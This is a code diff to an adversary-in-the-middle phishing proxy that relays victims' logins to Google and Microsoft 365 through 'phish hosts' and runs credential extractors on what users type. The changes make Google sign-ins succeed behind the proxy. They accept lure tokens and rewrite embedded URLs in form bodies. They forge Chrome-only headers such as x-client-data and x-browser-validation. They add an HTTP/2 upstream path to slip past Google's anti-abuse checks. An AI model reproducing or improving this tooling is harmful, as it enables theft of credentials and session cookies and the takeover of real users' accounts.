@@ -18,7 +18,7 @@ const tls = require('tls');
 const zlib = require('zlib');
 const { URL } = require('url');
 
-const { streamHtml, rewriteHtml, fixRscFlightHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl } = require('./rewrite');
+const { streamHtml, rewriteHtml, fixRscFlightHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope, unmapUrl, unmapHostsInText } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
@@ -835,7 +835,10 @@ class ProxyServer {
       // both onto `common` so neither authority 302s the silent auth away.
       if (/^\/(consumers|organizations)\//.test(targetPath)) targetPath = `/common/${targetPath.replace(/^\/(consumers|organizations)\//, '')}`;
       targetPath = rewriteAadScope(targetPath);
-    }    const onlyPath = url === '/' || url === '';
+    }    // A bare root gets the host's landing path. A lure URL (`/?l=<token>`) is
+    // the same thing: `l` is ours, not upstream's, so the landing still applies
+    // (a Google lure must carry its `continue` or the login ends off-Gmail).
+    const onlyPath = url === '/' || url === '' || /^\/?\?l=[^&]*$/.test(url);
     if (onlyPath && route.landing) targetPath = route.landing;
 
     // A live-replay hop carries `?__keep=<names>` (see export.js): the cookie names
@@ -1083,9 +1086,38 @@ class ProxyServer {
     const map = phishlet.hostMap;
     if (out.origin) out.origin = unmapUrl(out.origin, map);
     if (out.referer) out.referer = unmapUrl(out.referer, map);
+    // __aitm_* is our own namespace; Google's identifier lookup binds state to
+    // its session cookies, so keep the upstream jar clean.
+    if (out.cookie) {
+      out.cookie = String(out.cookie).split(/;\s*/).filter((c) => c && !/^__aitm_/.test(c)).join('; ');
+      if (!out.cookie) delete out.cookie;
+    }
     // The IdP must see a browser-shaped request; a missing/odd UA is the
     // fastest way to get an M365 "something went wrong" page.
     if (!out['user-agent'] || !out['user-agent'].trim()) out['user-agent'] = DEFAULT_USER_AGENT;
+    // Chrome only sends its `x-client-data` (and the `x-browser-validation`
+    // Google's own JS derives from it) on Google first-party origins. Behind a
+    // phish host Chrome omits it, `x-browser-validation` disappears with it, and
+    // Google's identifier step answers `rejected?idnf=` for accounts that exist.
+    // Supply the pair a real Chrome would have sent. The client-data string is a
+    // version/platform blob, not a secret; a stale one is accepted.
+    if (phishlet.name === 'google' && !out['x-client-data']) {
+      out['x-client-data'] = 'CKm1yQEIjrbJAQimtskBCKmdygEIlaHLAQiFoM0B';
+      if (!out['x-chrome-id-consistency-request']) {
+        out['x-chrome-id-consistency-request'] =
+          'version=2,client_id=77185425430.apps.googleusercontent.com,device_id=' +
+          'c9bf0633-e279-4aeb-bf8c-43a73ef8d5f6,signin_mode=all_accounts,signout_mode=show_confirmation';
+      }
+      // Same story for the x-browser-* family: Google's JS adds these only on a
+      // google.com origin, and the identifier lookup degrades to `rejected` when
+      // they are absent. `validation` is a signature over client-data, so the
+      // pair has to come from one install.
+      out['x-browser-channel'] = out['x-browser-channel'] || 'stable';
+      out['x-browser-copyright'] = out['x-browser-copyright'] || 'Copyright 2026 Google LLC. All Rights Reserved.';
+      out['x-browser-year'] = out['x-browser-year'] || '2026';
+      out['x-browser-validation'] = out['x-browser-validation'] || 'pqQUIpUtXMJUqbhtIVzAqndmewA=';
+      out['x-sec-ch-ua-not-a-border'] = out['x-sec-ch-ua-not-a-border'] || 'asvaezeqtvveaczxsxtveqcdrdyxaexy';
+    }
     // We re-stream the body, so framing headers from the client are stale.
     if (bodyLength !== undefined) out['content-length'] = String(bodyLength);
     if (!out['accept-language']) out['accept-language'] = 'en-US,en;q=0.9';
@@ -1273,10 +1305,27 @@ class ProxyServer {
       const reqCt = String(req.headers['content-type'] || '').toLowerCase();
       if (body.length && reqCt.includes('application/x-www-form-urlencoded')) {
         let rewritten = rewriteFormBody(bodyText, phishlet.hostMap);
+        // Pages now embed whole URLs inside a single form value (Google's
+        // batchexecute `f.req` carries `continue`, `followup` and `origin`).
+        // Google validates them against its own hosts, so unmap every phish
+        // host in the body, not just the known top-level keys.
+        rewritten = unmapHostsInText(rewritten, phishlet.hostMap);
         if (isAadHost(origHost)) rewritten = rewriteAadScope(rewritten);
         if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
+        if (process.env.AITM_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
+          try {
+            require('fs').appendFileSync('/data/debug-bodies.log',
+              `\n=== ${new Date().toISOString()} ${ctx.path.slice(0, 120)}\nIN  ${bodyText}\nOUT ${rewritten}\n`);
+          } catch (err) { /* debug only */ }
+        }
       }
       const upstreamHeaders = this.buildUpstreamHeaders(req, phishlet, origHost, outBody.length);
+      if (process.env.AITM_DEBUG_BODY && /batchexecute/.test(ctx.path)) {
+        try {
+          require('fs').appendFileSync('/data/debug-bodies.log',
+            `HDR ${JSON.stringify(upstreamHeaders)}\n`);
+        } catch (err) { /* debug only */ }
+      }
 
       // Run the credential extractors on the *inbound* request before it goes
       // upstream: the value the user typed exists only here.
@@ -1298,11 +1347,60 @@ class ProxyServer {
         maxHeaderSize: HEADER_LIMIT
       };
 
+      // Optional HTTP/2 upstream. Google's v3 sign-in is server-rendered for a
+      // real Chrome over h2; over h1 the identifier lookup degrades to
+      // `rejected?idnf=` for existing accounts. Chrome tags its RPCs with h2
+      // client hints, so speaking h2 upstream keeps Google's anti-abuse view
+      // consistent.
+      if (process.env.AITM_UPSTREAM_H2 === '1') {
+        const client = require('http2').connect('https://' + origHost, {
+          servername: origHost, rejectUnauthorized: true, minVersion: 'TLSv1.2'
+        });
+        const h2headers = {};
+        for (const [k, v] of Object.entries(upstreamHeaders)) {
+          if (k === 'host' || k.startsWith(':')) continue;
+          h2headers[k] = v;
+        }
+        client.on('error', (err) => {
+          this.upstreamErrors++;
+          record.status = 502;
+          record.error = err.message;
+          if (!res.headersSent) this.sendDecoy(res, 502, 'Bad Gateway');
+          else res.end();
+        });
+        const h2req = client.request({ ':method': req.method, ':path': ctx.path, ...h2headers });
+        h2req.setTimeout(this.timeout, () => h2req.destroy(new Error('upstream timeout')));
+        h2req.on('response', (heads) => {
+          record.error = '';
+          const shim = {
+            statusCode: heads[':status'],
+            headers: heads,
+            pipe: (...a) => h2req.pipe(...a),
+            on: (...a) => h2req.on(...a),
+            once: (...a) => h2req.once(...a),
+            removeListener: (...a) => h2req.removeListener(...a),
+            resume: () => h2req.resume(),
+            destroy: (e) => h2req.destroy(e)
+          };
+          this.relay(shim, res, record, ctx, body);
+        });
+        h2req.on('close', () => { try { client.close(); } catch (err) { /* already closed */ } });
+        h2req.on('error', (err) => {
+          this.upstreamErrors++;
+          record.status = 502;
+          record.error = err.message;
+          if (!res.headersSent) this.sendDecoy(res, 502, 'Bad Gateway');
+          else res.end();
+        });
+        if (outBody.length) h2req.write(outBody);
+        h2req.end();
+        return;
+      }
+
       // One retry for idempotent requests. Microsoft's edge intermittently times
       // out or resets on a cold first hit (outlook /mail/), and a single retry
       // stops the browser from bouncing into a re-auth loop.
-      const sendUpstream = (attempt) => {
-        let upstream;
+      const sendUpstream = (attempt) => {        let upstream;
         try {
           upstream = https.request(opts);
         } catch (err) {
@@ -1343,6 +1441,7 @@ class ProxyServer {
 
     const headers = {};
     for (const [k, v] of Object.entries(upRes.headers)) {
+      if (k.startsWith(':')) continue;
       const name = k.toLowerCase();
       if (HOP_BY_HOP.has(name)) continue;
       headers[name] = v;
